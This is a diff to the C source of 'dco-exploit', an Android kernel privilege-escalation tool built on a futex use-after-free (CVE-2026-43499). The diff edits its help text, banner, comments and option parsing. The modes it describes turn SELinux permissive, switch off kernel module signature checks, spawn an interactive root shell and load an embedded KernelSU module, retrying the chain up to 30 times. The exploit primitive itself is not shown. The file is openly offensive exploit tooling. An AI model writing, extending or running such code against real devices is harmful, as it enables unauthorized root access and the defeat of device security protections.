@@ -1,7 +1,7 @@
 /*
- * dco-exploit - self-contained 43499 privilege escalation (no DirtyFrag,
- * no Magisk). Every mode is built on the CVE-2026-43499 (futex PI
- * dangling-waiter UAF) write primitive and starts from a plain adb shell.
+ * dco-exploit - self-contained CVE-2026-43499 privilege escalation.
+ * Every mode is built on the 43499 (futex PI dangling-waiter UAF) write
+ * primitive and starts from a plain adb shell.
  *
  * Modes:
  *   --permissive-selinux     write selinux_state.enforcing = 0 via 43499
@@ -47,13 +47,12 @@ static void usage(const char *p)
         "usage: %s [options]\n"
         "  --permissive-selinux     SELinux -> permissive (43499 write prim)\n"
         "  --disable-sig-enforcing  module sig_enforce -> 0 (43499 write prim)\n"
-        "  --full-bakasu            full chain (43499 only): one donor-root run\n"
-        "                           (permissive + caps + securebits + uid=0 +\n"
-        "                           sigoff) -> libksud insmod embedded BakaSU/\n"
-        "                           KernelSU ko; no DirtyFrag, no Magisk\n"
+        "  --full-bakasu            full chain: one donor-root run (permissive\n"
+        "                           + caps + securebits + uid=0 + sigoff) ->\n"
+        "                           libksud insmod embedded BakaSU/KernelSU ko\n"
         "  --root-shell             standalone: single 43499 run -> uid=0 + caps\n"
-        "                           (permissive) -> interactive root sh; no\n"
-        "                           DirtyFrag / no Magisk; retries bad matches.\n"
+        "                           (permissive) -> interactive root sh;\n"
+        "                           retries bad matches.\n"
         "                           sig_enforce stays on unless combined with\n"
         "                           --disable-sig-enforcing (+1 walk)\n"
         "  -h, --help               this help\n", p);
@@ -67,13 +66,6 @@ static int parse_args(int argc, char **argv)
         if (!strcmp(argv[i], "--permissive-selinux")) g_permissive = 1;
         else if (!strcmp(argv[i], "--disable-sig-enforcing")) g_sigoff = 1;
         else if (!strcmp(argv[i], "--full-bakasu")) g_bakasu = 1;
-        else if (!strcmp(argv[i], "--full-magiskd") ||
-                 !strcmp(argv[i], "--no-magisk")) {
-            fprintf(stderr, "[!] %s was removed: this build is pure 43499 -> "
-                    "KernelSU (no DirtyFrag / no Magisk); use --full-bakasu\n",
-                    argv[i]);
-            return -1;
-        }
         else if (!strcmp(argv[i], "--root-shell")) g_rootshell = 1;
         else if (!strcmp(argv[i], "-h") || !strcmp(argv[i], "--help")) {
             usage(argv[0]); return -1;
@@ -109,7 +101,7 @@ static void banner(void)
 {
     fprintf(stderr,
         "\n=== dco-exploit (CVE-2026-43499 chain) ===\n"
-        "    single-run 43499 -> root -> KernelSU LKM (no DirtyFrag/Magisk)\n"
+        "    single-run 43499 -> root -> KernelSU LKM\n"
         "    mode: %s\n\n",
         g_rootshell ? "root-shell" :
         (g_bakasu ? "full-bakasu" :
@@ -210,8 +202,7 @@ static int log_count(const char *path, const char *needle, int *readable)
  * Used by:
  *   --root-shell   script=root_shell.sh     marker=.root_shell_ok   sigoff=opt
  *   --full-bakasu  script=bakasu_insmod.sh  marker=.bakasu_ok       sigoff=1
- *                  (loads the embedded KernelSU ko in the same root process;
- *                   no DirtyFrag, no Magisk)
+ *                  (loads the embedded KernelSU ko in the same root process)
  *
  * Success is a lottery per loader process (KernelSnitch must find a TRUE
  * 5/5 module-base match; a bad match gives a dead first walk, usually
@@ -232,8 +223,8 @@ static int run_43499_shell_chain(const char *label, const char *script,
     snprintf(mark_test, sizeof(mark_test), "test -s " WORKDIR "/%s", marker);
     snprintf(b0, sizeof(b0), "%s", get_bootid());
     fprintf(stderr, "[+] %s: boot=%s uptime=%.0f\n", label, b0, up0);
-    fprintf(stderr, "[+] %s: single 43499 chain -> uid=0+caps -> %s "
-            "(no DirtyFrag/Magisk)\n", label, script);
+    fprintf(stderr, "[+] %s: single 43499 chain -> uid=0+caps -> %s\n",
+            label, script);
 
     for (try = 1; try <= 30; try++) {
         pid_t pid;
